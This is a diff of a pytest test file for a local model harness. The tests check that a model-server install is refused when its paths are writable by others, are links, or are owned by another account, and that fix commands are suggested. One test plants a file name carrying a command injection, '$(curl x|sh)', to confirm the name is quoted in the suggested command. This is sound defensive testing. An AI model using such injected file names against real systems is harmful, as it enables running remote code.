@@ -10,9 +10,11 @@ import pytest
 import yaml
 
 from localharness.config.loader import ConfigLoader
-from localharness.provider.model_library import flash_next_quant, strata_install, strata_roots
+from localharness.provider import strata
+from localharness.provider.model_library import flash_next_quant, strata_install, strata_problems, strata_roots
 from tests.unit.gguf_support import write_gguf
-from tests.unit.strata_fixture import CONFIG_NAME, flash_next, strata_config, strata_tree
+from tests.unit.strata_fixture import (  # noqa: F401 — private_group is an autouse fixture
+    CONFIG_NAME, flash_next, group_is_shared, private_group, strata_config, strata_record, strata_tree)
 
 PROVIDER = {"provider_type": "vllm", "base_url": "http://127.0.0.1:9/v1", "default_model": "m"}
 
@@ -59,7 +61,7 @@ def _layers(tmp_path: Path, *, g_cfg=None, ws_cfg=None):
 
 def test_a_fake_install_at_strata_dir_is_sensed(tmp_path):
     engine, shard1, _ = _setup(tmp_path)
-    loader, _ = _layers(tmp_path, g_cfg={"autosense": {"strata_dir": str(engine)}})
+    loader, _ = _layers(tmp_path, g_cfg={"autosense": {"strata_dir": str(engine.parent)}})
     harness = loader.load_harness()
     install = strata_install(strata_roots(harness.autosense), {_real(shard1)})
     assert install.engine_dir == engine
@@ -75,11 +77,20 @@ def test_a_symlinked_server_py_is_not_an_install(tmp_path):
     assert _sense(engine, shard1) is None
 
 
-@pytest.mark.parametrize("directory, mode", [(".", 0o775), ("serve", 0o777), ("engine", 0o775), (".venv/bin", 0o757)])
-def test_a_group_or_world_writable_directory_is_not_an_install(tmp_path, directory, mode):
+@pytest.mark.parametrize("directory, mode", [(".", 0o777), ("serve", 0o777), ("engine", 0o757), (".venv/bin", 0o757)])
+def test_a_world_writable_directory_is_not_an_install(tmp_path, directory, mode):
     engine, shard1, _ = _setup(tmp_path)
     assert _sense(engine, shard1) is not None
     (engine / directory).chmod(mode)
+    assert _sense(engine, shard1) is None
+
+
+@pytest.mark.parametrize("path", [".", "serve", "engine", ".venv/bin", "serve/server.py", "engine/strata", CONFIG_NAME])
+def test_a_group_writable_path_is_an_install_when_the_group_is_private_and_not_when_it_is_shared(tmp_path, monkeypatch, path):
+    engine, shard1, _ = _setup(tmp_path)
+    (engine / path).chmod(0o775)
+    assert _sense(engine, shard1) is not None
+    group_is_shared(monkeypatch)
     assert _sense(engine, shard1) is None
 
 
@@ -111,12 +122,33 @@ def test_a_venv_python_linked_to_a_writable_file_or_nothing_is_not_an_install(tm
     python = engine / ".venv" / "bin" / "python"
     base = tmp_path / "base-python"
     base.write_text("")
-    base.chmod(0o777)
+    base.chmod(0o757)
     python.unlink()
     python.symlink_to(base)
     assert _sense(engine, shard1) is None
     base.unlink()
     assert _sense(engine, shard1) is None
+
+
+def test_a_venv_python_target_the_user_owns_with_a_private_group_is_an_install_and_with_a_shared_one_is_not(tmp_path, monkeypatch):
+    engine, shard1, _ = _setup(tmp_path)
+    assert _sense(engine, shard1) is not None
+    group_is_shared(monkeypatch)
+    assert _sense(engine, shard1) is None
+
+
+@pytest.mark.parametrize("mode, accepted", [(0o755, True), (0o775, False), (0o757, False)])
+def test_a_root_owned_venv_python_target_must_be_closed_to_group_and_world(tmp_path, monkeypatch, mode, accepted):
+    engine, shard1, _ = _setup(tmp_path)
+    target = Path(os.path.realpath(engine / ".venv" / "bin" / "python"))
+    target.chmod(mode)
+    stat = os.stat
+
+    def as_root(path, *a, **k):
+        st = stat(path, *a, **k)
+        return os.stat_result((st.st_mode, st.st_ino, st.st_dev, st.st_nlink, 0, st.st_gid, st.st_size, 0, 0, 0)) if str(path) == str(target) else st
+    monkeypatch.setattr(os, "stat", as_root)
+    assert (_sense(engine, shard1) is not None) is accepted
 
 
 def test_a_config_that_is_not_utf8_is_skipped(tmp_path):
@@ -154,19 +186,19 @@ def test_a_set_strata_dir_is_the_only_root_consulted(home):
     other.mkdir()
     loader, _ = _layers(home, g_cfg={"autosense": {"strata_dir": str(other)}})
     roots = strata_roots(loader.load_harness().autosense)
-    assert roots == (other,)
+    assert roots == (other / "terminal",)
     assert strata_install(roots, {_real(shard1)}) is None
 
 
 def test_the_default_roots_prefer_home_strata_then_src_strata(home):
     from localharness.config.models import AutosenseConfig
     roots = strata_roots(AutosenseConfig())
-    assert roots == (home / "Strata", home / "src" / "Strata")
+    assert roots == (home / "Strata" / "terminal", home / "src" / "Strata" / "terminal")
     assert strata_install(roots, set()) is None
     _, shard1, _ = _setup(home, "src")
-    assert strata_install(roots, {_real(shard1)}).engine_dir == home / "src" / "Strata"
+    assert strata_install(roots, {_real(shard1)}).engine_dir == home / "src" / "Strata" / "terminal"
     _setup(home)
-    assert strata_install(roots, {_real(shard1)}).engine_dir == home / "Strata"
+    assert strata_install(roots, {_real(shard1)}).engine_dir == home / "Strata" / "terminal"
 
 
 def test_a_root_that_is_a_symlink_is_not_an_install(tmp_path):
@@ -174,6 +206,60 @@ def test_a_root_that_is_a_symlink_is_not_an_install(tmp_path):
     link = tmp_path / "link"
     link.symlink_to(engine)
     assert strata_install((link,), {_real(shard1)}) is None
+
+
+def test_a_symlinked_clone_root_is_refused_by_discovery_and_by_the_launch_check(tmp_path):
+    engine, shard1, _ = _setup(tmp_path)
+    moved = engine.parent.rename(tmp_path / "real-clone")
+    (tmp_path / "Strata").symlink_to(moved)
+    linked = tmp_path / "Strata" / "terminal"
+    spec = strata_record(linked, shard1)
+    assert strata_install((moved / "terminal",), {_real(shard1)}) is not None
+    assert strata_install((linked,), {_real(shard1)}) is None
+    assert strata.verify_recorded(tmp_path, spec, None, None) == strata.NOT_AN_INSTALL.format(name=strata._auto._label(spec), engine_dir=str(linked))
+
+
+def test_a_clone_without_terminal_is_not_an_install(tmp_path):
+    engine, shard1, _ = _setup(tmp_path)
+    assert strata_install(strata_roots(_auto(engine.parent)), {_real(shard1)}).engine_dir == engine
+    engine.rename(engine.parent / "elsewhere")
+    assert strata_install(strata_roots(_auto(engine.parent)), {_real(shard1)}) is None
+
+
+def _auto(clone: Path):
+    from localharness.config.models import AutosenseConfig
+    return AutosenseConfig(strata_dir=str(clone))
+
+
+def _gone(data: Path) -> None:
+    data.rename(data.with_name("gone"))
+
+
+def _open(data: Path) -> None:
+    data.chmod(0o777)
+
+
+def _linked(data: Path) -> None:
+    data.rename(data.with_name("real"))
+    data.symlink_to("real")
+
+
+@pytest.mark.parametrize("damage, sentence", [
+    (_gone, "Strata-data is missing or is not a regular folder"),
+    (_open, "Strata-data can be written by other accounts — run: chmod go-w "),
+    (_linked, "Strata-data is a link; the harness runs only regular files")])
+def test_a_data_folder_beside_the_clone_that_is_missing_open_or_a_link_is_not_an_install(tmp_path, damage, sentence):
+    engine, shard1, _ = _setup(tmp_path)
+    assert _sense(engine, shard1) is not None
+    damage(engine.parent.parent / "Strata-data")
+    assert _sense(engine, shard1) is None
+    assert any(sentence in p for p in strata_problems((engine,), {_real(shard1)}))
+
+
+def test_a_missing_data_folder_says_what_to_do(tmp_path):
+    engine, shard1, _ = _setup(tmp_path)
+    _gone(engine.parent.parent / "Strata-data")
+    assert any("re-run it (localharness doctor shows how)" in p for p in strata_problems((engine,), {_real(shard1)}))
 
 
 def test_sensing_caches_nothing(tmp_path):
@@ -208,3 +294,75 @@ def test_a_workspace_strata_dir_is_dropped_and_the_global_stands(tmp_path):
     loader, _ = _layers(tmp_path / "b", g_cfg={"autosense": {"strata_dir": "/opt/Strata"}},
                         ws_cfg={"autosense": {"strata_dir": "/tmp/evil"}})
     assert loader.load_harness().autosense.strata_dir == "/opt/Strata"
+
+
+def test_a_missing_regular_file_is_said_to_be_missing(tmp_path):
+    engine, shard1, _ = _setup(tmp_path)
+    (engine / "serve" / "server.py").unlink()
+    assert strata_problems((engine,), {_real(shard1)}) == [f"{engine}/serve/server.py is missing or is not a regular file"]
+
+
+def test_a_file_owned_by_another_account_is_said_to_be_so(tmp_path, monkeypatch):
+    engine, shard1, _ = _setup(tmp_path)
+    monkeypatch.setattr(os, "getuid", lambda: os.geteuid() + 1)
+    assert f"{engine}/serve is owned by another account" in strata_problems((engine,), {_real(shard1)})
+
+
+def test_a_path_other_accounts_can_write_comes_with_the_command_that_closes_it(tmp_path):
+    engine, shard1, _ = _setup(tmp_path)
+    (engine / "serve").chmod(0o777)
+    assert strata_problems((engine,), {_real(shard1)}) == [
+        f"{engine}/serve can be written by other accounts — run: chmod go-w {engine}/serve"]
+
+
+def test_a_path_with_an_acl_entry_comes_with_the_command_that_removes_the_acl(tmp_path, monkeypatch):
+    engine, shard1, _ = _setup(tmp_path)
+    monkeypatch.setattr(os, "listxattr", lambda path, follow_symlinks=True: ["system.posix_acl_access"] if str(path).endswith("/serve") else [])
+    assert strata_problems((engine,), {_real(shard1)}) == [
+        f"{engine}/serve can be written by other accounts — run: setfacl -b {engine}/serve"]
+
+
+def test_an_interpreter_target_open_to_others_is_said_so_with_no_command(tmp_path, monkeypatch):
+    engine, shard1, _ = _setup(tmp_path)
+    target = os.path.realpath(engine / ".venv" / "bin" / "python")
+    os.chmod(target, 0o757)
+    assert strata_problems((engine,), {_real(shard1)}) == [f"{target} can be written by other accounts"]
+
+
+def test_a_link_where_a_file_is_required_is_said_to_be_a_link(tmp_path):
+    engine, shard1, _ = _setup(tmp_path)
+    (engine / "engine" / "strata").rename(engine / "engine" / "real")
+    (engine / "engine" / "strata").symlink_to("real")
+    assert strata_problems((engine,), {_real(shard1)}) == [
+        f"{engine}/engine/strata is a link; the harness runs only regular files"]
+
+
+def test_a_sound_tree_with_no_config_for_a_file_you_have_says_how_to_get_one(tmp_path):
+    engine, shard1, models = _setup(tmp_path)
+    assert strata_problems((engine,), {_real(models / "other.gguf")}) == [
+        f"{engine} has no config for a model file you have — localharness doctor says how to set one up"]
+
+
+def test_problems_are_reported_only_when_no_root_passes_and_for_the_first_root_that_exists(tmp_path):
+    engine, shard1, _ = _setup(tmp_path)
+    known = {_real(shard1)}
+    missing = tmp_path / "nowhere" / "terminal"
+    (engine / "serve").chmod(0o777)
+    assert strata_problems((missing, engine), known) == [f"{engine}/serve can be written by other accounts — run: chmod go-w {engine}/serve"]
+    (tmp_path / "second").mkdir()
+    other, shard2, _ = _setup(tmp_path / "second")
+    assert strata_problems((engine, other), known | {_real(shard2)}) == []
+    assert strata_problems((missing,), known) == []
+
+
+def test_a_hostile_config_name_is_quoted_in_the_command_and_escaped_in_the_sentence(tmp_path):
+    engine, shard1, _ = _setup(tmp_path)
+    for name in ("strata-$(curl x|sh).json", "strata-a b.json", "strata-a\nb.json"):
+        (engine / name).write_text(json.dumps(strata_config(shard1)))
+        (engine / name).chmod(0o666)
+    problems = strata_problems((engine,), {_real(shard1)})
+    quoted, spaced, newline = (next(p for p in problems if k in p) for k in ("curl", "a b", "\\x0a"))
+    assert quoted.endswith(f"chmod go-w '{engine}/strata-$(curl x|sh).json'")
+    assert spaced.endswith(f"chmod go-w '{engine}/strata-a b.json'")
+    assert newline == f"{engine}/strata-a\\x0ab.json can be written by other accounts"
+    assert not any("\n" in p for p in problems)
